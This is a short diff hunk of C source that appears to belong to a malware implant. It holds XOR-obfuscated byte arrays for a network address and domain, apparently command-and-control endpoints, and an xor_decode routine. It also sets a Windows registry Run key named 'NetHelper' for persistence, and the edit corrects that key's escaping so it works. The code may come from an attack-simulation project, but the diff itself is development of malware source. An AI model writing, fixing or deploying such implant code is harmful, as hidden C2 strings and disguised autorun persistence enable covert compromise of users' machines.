@@ -15,7 +15,7 @@ unsigned char enc_ip[] = {0x70, 0x72, 0x71, 0x6c, 0x72, 0x6c, 0x73, 0x73, 0x71, 
 unsigned char enc_dom[] = {0x31, 0x36, 0x23, 0x25, 0x27, 0x70, 0x6c, 0x23, 0x32, 0x36, 0x6f, 0x31, 0x2b, 0x2f, 0x6c, 0x36, 0x27, 0x31, 0x36, 0x00};
 
 /* Registry persistence key (plain) */
-static const char *REG_KEY = "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\NetHelper";
+static const char *REG_KEY = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\NetHelper";
 
 void xor_decode(unsigned char *buf, size_t len) {
     for (size_t i = 0; i < len; i++) buf[i] ^= XOR_KEY;
